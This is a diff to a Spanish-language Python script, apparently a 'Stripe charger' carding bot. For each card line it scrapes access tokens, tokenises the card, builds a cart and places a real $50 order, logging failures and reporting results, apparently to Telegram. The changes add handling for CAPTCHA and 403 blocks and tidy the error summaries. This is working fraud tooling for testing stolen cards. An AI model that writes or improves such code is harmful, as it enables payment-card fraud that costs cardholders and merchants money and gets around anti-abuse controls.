@@ -40,33 +40,43 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
     return texto[inicio:idx_der]
 
 
-def _formatear_respuesta_request(resp: requests.Response, max_len: int = 240) -> str:
-    """Extrae un resumen legible con el código HTTP y el cuerpo devuelto por el servidor."""
-    cuerpo = (resp.text or "").strip()
+def _texto_limpio(texto: str, max_len: int = 180) -> str:
+    """Limpia caracteres no imprimibles o de control para que Telegram no muestre símbolos."""
+    if not texto:
+        return ""
+    limpio = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in texto)
+    limpio = " ".join(limpio.split()).strip()
+    if len(limpio) > max_len:
+        return limpio[:max_len] + "..."
+    return limpio
+
+
+def _resumen_respuesta(resp: requests.Response) -> str:
+    """Resume el estado HTTP y el mensaje/JSON limpio de la request."""
+    texto_crudo = ""
     try:
         data = resp.json()
         if isinstance(data, dict):
-            desc = (
-                data.get("description")
-                or data.get("message")
-                or (data.get("error") or {}).get("message")
-                or (data.get("details") or {}).get("description")
-                or ""
-            )
-            if desc:
-                cuerpo_compacto = json.dumps(data, ensure_ascii=False)
-                resumen = f"{desc} | {cuerpo_compacto}"
-            else:
-                resumen = json.dumps(data, ensure_ascii=False)
+            app_err = ((data.get("details") or {}).get("applicationError") or {})
+            partes = [
+                str(app_err.get("code") or ""),
+                str(data.get("description") or ""),
+                str(data.get("message") or ""),
+                str(app_err.get("description") or ""),
+                str(data.get("completed") if "completed" in data else ""),
+            ]
+            texto_crudo = " | ".join(p for p in partes if p)
+            if not texto_crudo:
+                texto_crudo = json.dumps(data, ensure_ascii=False)
         else:
-            resumen = cuerpo
+            texto_crudo = str(data)
     except Exception:
-        resumen = cuerpo
+        texto_crudo = resp.text or ""
 
-    resumen = " ".join(resumen.split())
-    if len(resumen) > max_len:
-        resumen = resumen[:max_len] + "..."
-    return f"HTTP {resp.status_code} -> {resumen}" if resumen else f"HTTP {resp.status_code}"
+    limpio = _texto_limpio(texto_crudo, max_len=180)
+    if limpio:
+        return f"HTTP {resp.status_code}: {limpio}"
+    return f"HTTP {resp.status_code}"
 
 
 def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
@@ -108,9 +118,9 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         tokencart = _extraer_lr(source_tok, '"intId":-666,"accessToken":"', '"},"')
         tokee4444 = _extraer_lr(source_tok, '"intId":27,"accessToken":"', '"},"')
         if not tokee4444:
-            return False, f"No se pudo obtener TOKEE4444 ({_formatear_respuesta_request(resp_tok)})"
+            return False, f"No se pudo obtener TOKEE4444 ({_resumen_respuesta(resp_tok)})"
 
-        # 2. GET_TOKEN_FINAL (calculate cart)
+        # 2. GET_TOKEN_FINAL
         calc_payload = json.dumps({"cartId": "8b68ca0b-0467-4859-9d7a-4911045c239c"})
         calc_headers = {
             **headers_base_157,
@@ -176,18 +186,27 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         )
         source_gen = resp_gen.text
 
-        if '{"token":{"token":"' not in source_gen:
-            detalle_gen = _formatear_respuesta_request(resp_gen)
+        if (
+            '{"message":"Unexpected Payments exception","details":{}}' in source_gen
+            or '{"message":"Could not parse JSON","details":{}}' in source_gen
+        ):
+            msg_gen = f"CUSTOM: Payments exception / parse error ({_resumen_respuesta(resp_gen)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {detalle_gen}\n")
-            return False, detalle_gen
+                f.write(f"{linea_envio} | {msg_gen}\n")
+            return False, msg_gen
+
+        if '{"token":{"token":"' not in source_gen:
+            msg_err = _resumen_respuesta(resp_gen)
+            with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {msg_err}\n")
+            return False, msg_err
 
         token_cc = _extraer_lr(source_gen, '{"token":{"token":"', '","')
         if not token_cc:
-            detalle_gen = _formatear_respuesta_request(resp_gen)
+            msg_err = f"Token CC vacío ({_resumen_respuesta(resp_gen)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | Token CC vacío | {detalle_gen}\n")
-            return False, f"Token CC vacío | {detalle_gen}"
+                f.write(f"{linea_envio} | {msg_err}\n")
+            return False, msg_err
 
         # 4. get_visitor_id
         idd2 = str(uuid.uuid4())
@@ -220,7 +239,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
 
         holder_name = f"{first_name} {last_name}".lower()
 
-        # 6. TOKEN_V2 (payment-details)
+        # 6. TOKEN_V2 (payment-details) -> Aquí bota CAPTCHA_REQUIRED si exige token
         pay_details_payload = json.dumps({
             "details": {
                 "paymentMethod": "creditCard",
@@ -264,15 +283,26 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             data=pay_details_payload,
             timeout=15
         )
+        texto_details = resp_details.text or ""
+        if (
+            "CAPTCHA_REQUIRED" in texto_details
+            or "captchaToken is required" in texto_details
+            or resp_details.status_code == 403
+        ):
+            msg_captcha = f"CAPTCHA REQUIRED ({_resumen_respuesta(resp_details)})"
+            with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
+                f.write(f"{linea_envio} | {msg_captcha}\n")
+            return False, msg_captcha
+
         try:
             details_id = resp_details.json().get("detailsId", "")
         except Exception:
             details_id = ""
         if not details_id:
-            detalle_det = _formatear_respuesta_request(resp_details)
+            msg_det = f"Sin detailsId ({_resumen_respuesta(resp_details)})"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {detalle_det}\n")
-            return False, detalle_det
+                f.write(f"{linea_envio} | {msg_det}\n")
+            return False, msg_det
 
         # 7. CARRO_TOKEN ($50 ONE_TIME)
         cart_payload = json.dumps({
@@ -359,7 +389,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             timeout=20
         )
         source_place = resp_place.text
-        detalle_str = _formatear_respuesta_request(resp_place)
+        detalle_str = _resumen_respuesta(resp_place)
 
         if (
             '"completed":true}' in source_place.replace(" ", "").lower()
@@ -375,7 +405,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
         return False, detalle_str
 
     except Exception as e:
-        err_msg = f"Error en STRIPE CHARGER $50: {e}"
+        err_msg = f"Error en STRIPE CHARGER $50: {_texto_limpio(str(e), 150)}"
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
             f.write(f"{linea_cc} | {err_msg}\n")
         return False, err_msg
